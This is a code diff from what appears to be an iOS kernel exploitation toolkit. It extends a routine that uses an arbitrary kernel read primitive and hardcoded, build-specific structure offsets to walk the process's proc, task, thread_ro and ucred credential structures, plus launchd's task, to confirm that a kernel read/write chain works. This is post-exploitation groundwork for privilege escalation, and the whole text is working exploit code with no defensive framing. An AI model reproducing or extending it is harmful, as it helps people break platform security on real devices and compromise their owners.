@@ -213,11 +213,12 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
      bulkActive ? @"bulk_ack_cache (16B)" : @"sealed_read (ANE)"];
 
     BOOL krwChainOK = NO;
-    uint64_t selfProc = 0, inlineTask = 0, procRO = 0, prTask = 0;
+    uint64_t selfProc = 0, inlineTask = 0, procRO = 0, prTask = 0, procUcred = 0;
     uint64_t rawMap = 0, rawItkSpace = 0, rawBsdInfoRO = 0;
     uint32_t selfExcGuard = 0;
     uint64_t itkSpace = 0, bsdInfoRO = 0, rawIsTable = 0, rawIsTask = 0, decodedTable = 0;
-    uint64_t taskPortKobj = 0, threadPortKobj = 0, selfThreadTro = 0, troTask = 0;
+    uint64_t taskPortKobj = 0, threadPortKobj = 0, selfThreadTro = 0;
+    uint64_t troOwner = 0, troCred = 0, troProc = 0, troTask = 0;
     uint64_t selfThreadCpuData = 0;
     uint32_t selfThreadAst = 0;
     uint64_t launchdProc = 0, launchdTask = 0;
@@ -234,13 +235,15 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
         }
 
         inlineTask = selfProc + KP24A446ProcTaskOffset;
-        uint64_t rawProcRO = 0, rawPrTask = 0;
+        uint64_t rawProcRO = 0, rawPrTask = 0, rawProcUcred = 0;
         KPRead64(selfProc + KP24A446ProcROOffset, &rawProcRO);
         procRO = KPStripKernelPtr39(rawProcRO);
         if (KPIsKernelPtr39(procRO)) {
             KPRead64(procRO + KP24A446ProcROTaskOffset, &rawPrTask);
+            KPRead64(procRO + KP24A446ProcROUcredOffset, &rawProcUcred);
         }
         prTask = KPStripKernelPtr39(rawPrTask);
+        procUcred = KPStripKernelPtr39(rawProcUcred);
 
         KPRead64(inlineTask + KP24A446TaskMapOffset, &rawMap);
         KPRead64(inlineTask + KP24A446TaskItkSpaceOffset, &rawItkSpace);
@@ -288,7 +291,14 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
                 selfThreadCpuData = KPStripKernelPtr39(rawCpu);
                 selfThreadTro = KPStripKernelPtr39(rawTro);
                 if (KPIsKernelPtr39(selfThreadTro)) {
+                    uint64_t rawTroOwner = 0, rawTroCred = 0, rawTroProc = 0;
+                    KPRead64(selfThreadTro + KP24A446ThreadTroOwnerOffset, &rawTroOwner);
+                    KPRead64(selfThreadTro + KP24A446ThreadTroCredOffset, &rawTroCred);
+                    KPRead64(selfThreadTro + KP24A446ThreadTroProcOffset, &rawTroProc);
                     KPRead64(selfThreadTro + KP24A446ThreadTroTaskOffset, &rawTroTask);
+                    troOwner = KPStripKernelPtr39(rawTroOwner);
+                    troCred = KPStripKernelPtr39(rawTroCred);
+                    troProc = KPStripKernelPtr39(rawTroProc);
                     troTask = KPStripKernelPtr39(rawTroTask);
                 }
             }
@@ -332,7 +342,9 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
 
         krwChainOK = (prTask == inlineTask) && (bsdInfoRO == procRO) &&
                      (KPStripKernelPtr39(rawIsTask) == inlineTask) &&
-                     (taskPortKobj == inlineTask) && (troTask == inlineTask) &&
+                     (taskPortKobj == inlineTask) &&
+                     (troOwner == threadPortKobj && troProc == selfProc &&
+                      troCred == procUcred && troTask == inlineTask) &&
                      (launchdTroTask == launchdTask && launchdTask != 0);
     } @finally {
         KPS3EndBulkSession(bulkActive, report);
@@ -359,8 +371,11 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
      (unsigned long long)KPStripKernelPtr39(rawIsTable),
      (unsigned long long)decodedTable,
      (KPStripKernelPtr39(rawIsTask) == inlineTask) ? @"YES" : @"NO"];
-    [report appendFormat:@"self thread    = 0x%016llx t_tro=0x%016llx tro_task_match=%@ cpu_data=0x%016llx ast=0x%x\n",
+    [report appendFormat:@"self thread    = 0x%016llx t_tro=0x%016llx owner_match=%@ proc_match=%@ cred_match=%@ task_match=%@ cpu_data=0x%016llx ast=0x%x\n",
      (unsigned long long)threadPortKobj, (unsigned long long)selfThreadTro,
+     (troOwner == threadPortKobj) ? @"YES" : @"NO",
+     (troProc == selfProc) ? @"YES" : @"NO",
+     (troCred == procUcred) ? @"YES" : @"NO",
      (troTask == inlineTask) ? @"YES" : @"NO",
      (unsigned long long)selfThreadCpuData, selfThreadAst];
     [report appendFormat:@"launchd(pid=1) = proc=0x%016llx task=0x%016llx exc_guard=0x%x first_thr=0x%016llx tro_task_match=%@\n",
